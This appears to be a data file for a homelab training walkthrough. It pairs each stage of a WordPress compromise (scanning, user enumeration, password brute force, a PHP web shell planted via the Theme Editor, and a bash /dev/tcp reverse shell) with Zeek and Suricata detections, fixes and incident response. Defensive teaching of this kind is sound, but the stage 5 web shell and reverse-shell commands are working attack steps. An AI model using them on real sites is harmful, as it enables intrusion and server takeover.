@@ -1,0 +1,166 @@
+{
+  "title": "WordPress compromise walkthrough",
+  "scenario": "Recon to a reverse shell on a deliberately vulnerable WordPress box",
+  "intro": "A scripted walkthrough of a classic WordPress compromise in my homelab: nmap finds the site, gobuster finds WordPress, WPScan finds a username, a password list cracks the login, and the Theme Editor turns admin access into code execution. It's a scenario, not a live capture, against a box I built on purpose to be broken. The Security Onion side shows the telemetry each stage should raise. Build your own copy with the setup below before running any of this, and only ever against something you own or are licensed to test.",
+  "stages": [
+    {
+      "n": 1,
+      "name": "Recon",
+      "attack": "T1595 Active Scanning",
+      "secplus": "SY0-701 4.1 / 2.4 (recon, scanning) \u00b7 PT0-003 2.1",
+      "left": [
+        "$ nmap -sV -p- <LAB>.30",
+        "Starting Nmap 7.94 ( https://nmap.org )",
+        "Nmap scan report for <LAB>.30",
+        "22/tcp   open  ssh         OpenSSH 8.9p1 Ubuntu",
+        "80/tcp   open  http        Apache httpd 2.4.52 ((DVWA))",
+        "8080/tcp open  http-proxy  (WebGoat)",
+        "8081/tcp open  http        Apache httpd 2.4.52 ((Ubuntu))",
+        "Nmap done: 1 IP address (1 host up)",
+        "$ whatweb <LAB>.30:8081",
+        "<LAB>.30:8081 [200 OK] Apache[2.4.52], HTTPServer[Ubuntu][Apache/2.4.52], Title[0xDay Staging]"
+      ],
+      "right": [
+        "[zeek:conn] <LAB>.66 -> <LAB>.30, 65k+ short connections across the full port range",
+        "  -> full-port scan from one source, worth a baseline alert",
+        "[suricata] ET SCAN Nmap Scripting Engine User-Agent",
+        "classification: Attempted Information Leak"
+      ],
+      "takeaway": "A full-port, versioned scan shows three web ports on one host: the DVWA box, WebGoat, and a third plain-looking Apache site on 8081. That third one, with no obvious name yet, is the new target.",
+      "fix": "A full-port scan is loud over time, not in one packet. Alert on the fan-out and keep a port baseline so a newly opened service stands out."
+    },
+    {
+      "n": 2,
+      "name": "Content discovery",
+      "attack": "T1595.003 Active Scanning: Wordlist Scanning",
+      "secplus": "SY0-701 2.4 (content discovery, CMS fingerprinting) \u00b7 PT0-003 2.2",
+      "left": [
+        "$ gobuster dir -u http://<LAB>.30:8081/ -w /usr/share/wordlists/dirb/common.txt -x php",
+        "===============================================================",
+        "/wp-login.php        (Status: 200)",
+        "/wp-admin            (Status: 302)",
+        "/wp-content          (Status: 301)",
+        "/wp-includes         (Status: 301)",
+        "/xmlrpc.php          (Status: 405)",
+        "/readme.html         (Status: 200)",
+        "===============================================================",
+        "$ curl -s http://<LAB>.30:8081/readme.html | grep -i version",
+        "Version 6.4.2"
+      ],
+      "right": [
+        "[zeek:http] burst of 4xx/3xx from <LAB>.66, one path per request, dictionary-shaped",
+        "  -> directory and file brute force",
+        "[suricata] ET WEB_SERVER WordPress wp-login.php access from scanner UA",
+        "  -> fingerprinting a known CMS login path",
+        "classification: Web Application Attack"
+      ],
+      "takeaway": "wp-login.php and wp-content confirm WordPress before WPScan even runs, and the exposed readme.html hands over the exact version for free.",
+      "fix": "Delete readme.html and hide version strings from responses. A WAF or a rate-limited reverse proxy turns a dictionary scan into a blocked IP instead of a map."
+    },
+    {
+      "n": 3,
+      "name": "Username enumeration",
+      "attack": "T1589.003 Gather Victim Identity Information: Employee Names",
+      "secplus": "SY0-701 2.4 / 5.4 (user enumeration, hardening) \u00b7 PT0-003 2.2",
+      "left": [
+        "$ wpscan --url http://<LAB>.30:8081/ --enumerate u",
+        "[+] WordPress version 6.4.2 identified",
+        "[+] WordPress theme in use: twentytwentyfour",
+        "[i] User(s) Identified:",
+        "[+] admin",
+        " | Found By: Rss Generator (Passive Detection)",
+        " | Confirmed By: Author Id Brute Forcing (Aggressive Detection)",
+        "$ curl -s http://<LAB>.30:8081/wp-json/wp/v2/users | jq",
+        "[{\"id\":1,\"name\":\"admin\",\"slug\":\"admin\"}]"
+      ],
+      "right": [
+        "[zeek:http] GET /wp-json/wp/v2/users, then GET /?author=1 .. /?author=5",
+        "  -> author-ID sweep, a textbook WordPress user-enum pattern",
+        "[suricata] ET WEB_SPECIFIC_APPS WPScan User-Agent Detected",
+        "  -> the tool announces itself unless a custom UA is set"
+      ],
+      "takeaway": "WordPress hands out valid usernames for free through the REST API and the author archive unless both are locked down. One confirmed username, admin, is now the only piece missing a password.",
+      "fix": "Disable the anonymous user list in the REST API, strip display names from author URLs, and rename the default admin account to something that isn't guessable."
+    },
+    {
+      "n": 4,
+      "name": "Credential access",
+      "attack": "T1110.001 Brute Force: Password Guessing",
+      "secplus": "SY0-701 2.4 (brute force, account lockout) \u00b7 PT0-003 3.1",
+      "left": [
+        "$ wpscan --url http://<LAB>.30:8081/ -U admin -P /usr/share/wordlists/rockyou.txt",
+        "[!] Trying admin / 123456 Time: 00:00:04 <=====> ...",
+        "[!] Valid Combinations Found:",
+        " | Username: admin, Password: Summer2026!",
+        "[+] Finished: Sun Dec 13 11:31:09 2026"
+      ],
+      "right": [
+        "[zeek:http] 1,400+ POST /wp-login.php from <LAB>.66 in under 2 minutes",
+        "  nearly all return login_error; one returns 302 (success)",
+        "[suricata] ET WEB_SPECIFIC_APPS WordPress Brute Force Login Attempt",
+        "[fail2ban] would ban <LAB>.66 after 6 failures \u2014 this box has no jail configured",
+        "  -> the winning request lands well past where a lockout should have fired"
+      ],
+      "takeaway": "wp-login.php has no lockout in this build, so a password list runs to completion. One weak, guessable password ends the brute force.",
+      "fix": "A login-attempt limiter plus fail2ban on wp-login.php, a strong unique password, and MFA on admin accounts stop this stage outright."
+    },
+    {
+      "n": 5,
+      "name": "Exploitation",
+      "attack": "T1505.003 Server Software Component: Web Shell",
+      "secplus": "SY0-701 2.3 / 2.4 (RCE, web shell) \u00b7 PT0-003 3.2",
+      "left": [
+        "$ curl -s -c cookies.txt -d 'log=admin&pwd=Summer2026!&wp-submit=Log In' http://<LAB>.30:8081/wp-login.php",
+        "# in wp-admin: Appearance -> Theme Editor -> 404.php, paste and save:",
+        "<?php if (isset($_GET['c'])) { system($_GET['c']); } ?>",
+        "$ curl 'http://<LAB>.30:8081/wp-content/themes/twentytwentyfour/404.php?c=id'",
+        "uid=33(www-data) gid=33(www-data) groups=33(www-data)",
+        "$ nc -lvnp 4444 &",
+        "$ curl -G 'http://<LAB>.30:8081/wp-content/themes/twentytwentyfour/404.php' \\",
+        "    --data-urlencode 'c=bash -c \"bash -i >& /dev/tcp/<LAB>.66/4444 0>&1\"'",
+        "# listener:",
+        "connect to [<LAB>.66] from (UNKNOWN) [<LAB>.30] 51290",
+        "www-data@ubuntu-web:/var/www/html$"
+      ],
+      "right": [
+        "[zeek:http] POST /wp-login.php 302 (admin), then POST /wp-admin/theme-editor.php, same session",
+        "  -> a login immediately followed by a write to a template file",
+        "[zeek:files] 404.php rewritten, mime text/x-php, size changed",
+        "  -> file integrity monitoring would flag this if it were enabled",
+        "[zeek:conn] outbound TCP <LAB>.30:* -> <LAB>.66:4444, long-lived, no HTTP after the handshake",
+        "  -> looks nothing like a web response; classic reverse-shell shape",
+        "[suricata] ET SHELLCODE generic shell access pattern",
+        "classification: Web Application Attack -> Command and Control"
+      ],
+      "takeaway": "Admin access to wp-admin is already full control of the site's content, but the Theme Editor turns it into code execution on the server: the attacker writes PHP, a web request runs it as www-data, and a netcat listener catches the callback.",
+      "fix": "Set DISALLOW_FILE_EDIT so wp-admin cannot write PHP files, outbound-filter the web host so it cannot open new connections of its own, and alert on long-lived outbound TCP from a server that only expects inbound HTTP."
+    },
+    {
+      "n": 6,
+      "name": "Detection and response",
+      "attack": "Blue team: the whole chain in one view",
+      "secplus": "SY0-701 4.3 / 4.8 (incident response, SIEM) \u00b7 PT0-003 5.1",
+      "left": [
+        "# Pivot the stages into one incident timeline:",
+        "$ so-review --host <LAB>.30 --last 20m",
+        "11:20  full-port scan              (stage 1)",
+        "11:24  wp-login / wp-content hits  (stage 2)",
+        "11:27  author-id sweep + REST hit  (stage 3)",
+        "11:31  wp-login brute-force burst  (stage 4)",
+        "11:38  theme-editor write, 404.php (stage 5)",
+        "11:39  outbound TCP to :4444       (stage 5)",
+        "# one host, six alerts, one story"
+      ],
+      "right": [
+        "IR steps (NIST-style):",
+        "  identify: correlate the six alerts to one source and one account (admin)",
+        "  contain: isolate <LAB>.30, kill the reverse shell, block <LAB>.66 outbound",
+        "  eradicate: delete 404.php, diff the theme against a clean copy, rotate admin + DB passwords, check other themes/plugins for webshells",
+        "  recover: restore from a known-good backup if in doubt, bring the site back",
+        "  lessons: a login lockout or a file-edit lockdown would have stopped this at stage 4 or 5"
+      ],
+      "takeaway": "The exploit chain has six stages and six separate signals. A SOC analyst doesn't need to stop the first scan; they need to recognize the pattern once the alerts line up.",
+      "fix": "Detection plus response, same as any other intrusion: the boring technical fixes (lockdown, lockout, patching, backups) matter more than the one clever step that got the attacker in."
+    }
+  ]
+}
